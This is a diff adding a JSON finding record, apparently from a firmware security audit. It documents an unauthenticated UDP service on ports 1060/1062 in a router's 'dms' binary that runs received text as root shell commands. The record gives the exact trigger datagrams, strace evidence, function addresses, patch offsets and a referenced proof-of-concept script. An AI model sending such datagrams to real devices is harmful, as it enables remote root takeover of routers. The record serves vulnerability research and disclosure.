@@ -1,0 +1,32 @@
+{
+ "candidate_id": "F-08",
+ "verdict": "pass",
+ "impact_proven": "command_exec",
+ "evidence": [
+  "run#1 (fresh restart, qemu-arm-static -strace /bin/dms): strace bind(29,{AF_INET,sin_port=htons(1060),sin_addr=0.0.0.0})=0, bind(30,{AF_INET,sin_port=htons(1062),sin_addr=0.0.0.0})=0 -> UDP listeners 0.0.0.0:1060/1062",
+  "run#1: sendto(127.0.0.1:1060,'echo read; touch /tmp/ate_pwn_1060\\\\n') -> guest file /home/kali/fw/rootfs/tmp/ate_pwn_1060 created; strace execve(\"/bin/sh\",{\"sh\",\"-c\",\"echo read; touch /tmp/ate_pwn_1060\"})",
+  "run#2: UDP 1062 same payload -> execve(\"/bin/sh\",{\"sh\",\"-c\",\"echo read; touch /tmp/ate_pwn_1062\"}); file created",
+  "run#3: probe/verify_ate3.sh: 3 fresh restart rounds x (127.0.0.1, 192.168.1.1) x (1060,1062) -> 12/12 guest /tmp/ate_v3_{r1,r2,r3}[_lan]_{1060,1062} created",
+  "run#4: after set_password (activate_status=2): payload 'echo read; touch /tmp/ate_active_1060/1062' still executed -> not gated to factory-default state",
+  "control#1: same payload to closed UDP port 1061 -> no marker after 20s polling (unreachable-path control fails as expected)",
+  "control#2: FUN_004ad2fc patched to 'bx lr' (file offset 0x49d2fc), fresh restart, payload to UDP 1060 and 1062 -> no marker (patched-path control fails as expected); dms restored and positive re-check marker created",
+  "poc: probe/poc_F08.py --target 127.0.0.1:1060 --payload 'echo read; touch /tmp/poc_f08_t1' --marker-file <rootfs>/tmp/poc_f08_t1 -> VERDICT: PASS; same on 1062 -> PASS; port 1061 -> FAIL; --safe blocks payload containing 'reboot'",
+  "emulation host has no netfilter rules (iptables -S all ACCEPT); listener bound 0.0.0.0:1060/1062; datagram sent from the Windows host to 192.168.129.133:1060 also created guest marker /tmp/ate_wan_1797257571 (bind-all check, not a real-device WAN firewall test)",
+  "run#5: rootfs/bin/dms restored to pristine firmware binary (md5 c7b9c5baa31ea870455dc67383efff7f == binaries/dms == dms.orig; 0 bytes diff) -> demo_F08.sh: UDP 1060/1062 PASS uid=0(root), 1061 FAIL; F-08 needs no code patch (poc_patch.needed=false)"
+ ],
+ "reproducibility": "3/3",
+ "poc_patch": {
+  "needed": false,
+  "diff": "",
+  "rationale": "no change needed; trigger is a single UDP datagram on port 1060 or 1062; single-file PoC saved at probe/poc_F08.py (stdlib only, --target/--payload/--timeout/--safe, marker check via --marker-file)"
+ },
+ "next_probe": "send the same UDP datagram from a WAN-side interface (pppoe-internet or real WAN) to 1060/1062 to check whether default netfilter allows it",
+ "severity_final": "P1",
+ "notes_for_report": "ATE UDP service: apps_ateInit@0x004adb98 (from wlanBusinessInit@0x00479dd8) binds 0.0.0.0:1060/1062 from conf/radioExtra.cap ate_server_port; thread FUN_00476510@0x00476510 recvfrom -> MmtAteParse@0x004ada20 splits lines by \\\\n -> FUN_004ad2fc@0x004ad2fc executes systemExec(param_1) when line contains 'echo ' and 'read', popen(param_1,\"r\") when it contains 'cat ', default systemExec(param_1) otherwise. No auth/source check. Verified 3/3 from 127.0.0.1 and LAN 192.168.1.1, still active after activation (activate_status=2).",
+ "binary_state": {
+  "dms_md5": "c7b9c5baa31ea870455dc67383efff7f",
+  "matches_original": true,
+  "patches": [],
+  "note": "earlier linkDownBrLan 4-byte bx lr patch was only for HTTP chain testing; restored before final F-08 verification"
+ }
+}
